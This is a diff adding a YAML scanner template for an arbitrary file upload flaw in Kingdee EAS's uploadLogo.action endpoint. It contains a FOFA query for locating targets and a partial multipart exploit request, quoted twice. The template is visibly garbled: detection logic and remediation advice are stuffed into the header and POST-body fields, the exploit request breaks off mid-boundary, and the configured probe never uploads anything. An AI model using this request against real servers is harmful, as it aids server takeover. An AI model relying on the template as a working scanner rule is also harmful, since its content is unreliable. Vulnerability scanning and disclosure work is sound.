@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-4041'
+Name: '金蝶EAS uploadlogo存在任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/portal/res/file/upload/{{uploadfilename}}'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.3
+      Accept: */*
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: uploadfilename
+      group: 0
+      regex:
+      - '\d+\.jsp'
+      internal: true
+      matchers:
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body_2,"65025")
+      修复建议
+      1、请联系厂商进行修复或升级到安全版本。2、如非必要，禁止公网访问该系统。3、设置白名单访问。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶EAS uploadlogo存在任意文件上传
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E金蝶EAS uploadlogo存在任意文件上传，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/663502f18bf49.docx" title="渗透安全HackTwo-金蝶EAS uploadlogo存在任意文件上传.docx"%3E渗透安全HackTwo-金蝶EAS uploadlogo存在任意文件上传.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  金蝶EAS uploadlogo存在任意文件上传
+  漏洞描述
+  金蝶EAS uploadlogo存在任意文件上传,攻击者可通过此漏洞获取服务器权限。
+  漏洞复现
+  Fofa
+  app="Kingdee-EAS"
+  部分界面如下
+  3、隐患url,复现如下
+  POST /plt_portal/setting/uploadLogo.action HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundarycxkT8bV6WLIUzm2p
+  ------WebKitFormBoundarycxkT8bV6WLIUzm2p
+  Content-Disposition: form-data; name="chooseLanguage_top"
+  ch
+  ------WebKitFormBoundarycxkT8bV6WLIUzm2p
+  Content-Disposition: form-data; name="dataCenter"
+  xx
+  ------WebKitFormBoun
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-2532）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102532
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶EAS uploadlogo存在任意文件上传
+    Description: |
+      【语料描述】金蝶EAS uploadlogo存在任意文件上传
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E金蝶EAS uploadlogo存在任意文件上传，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/663502f18bf49.docx" title="渗透安全HackTwo-金蝶EAS uploadlogo存在任意文件上传.docx"%3E渗透安全HackTwo-金蝶EAS uploadlogo存在任意文件上传.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      金蝶EAS uploadlogo存在任意文件上传
+      漏洞描述
+      金蝶EAS uploadlogo存在任意文件上传,攻击者可通过此漏洞获取服务器权限。
+      漏洞复现
+      Fofa
+      app="Kingdee-EAS"
+      部分界面如下
+      3、隐患url,复现如下
+      POST /plt_portal/setting/uploadLogo.action HTTP/1.1
+      Host: {{Hostname}}
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundarycxkT8bV6WLIUzm2p
+      ------WebKitFormBoundarycxkT8bV6WLIUzm2p
+      Content-Disposition: form-data; name="chooseLanguage_top"
+      ch
+      ------WebKitFormBoundarycxkT8bV6WLIUzm2p
+      Content-Disposition: form-data; name="dataCenter"
+      xx
+      ------WebKitFormBoun
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-2532）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-2532)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-2532). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
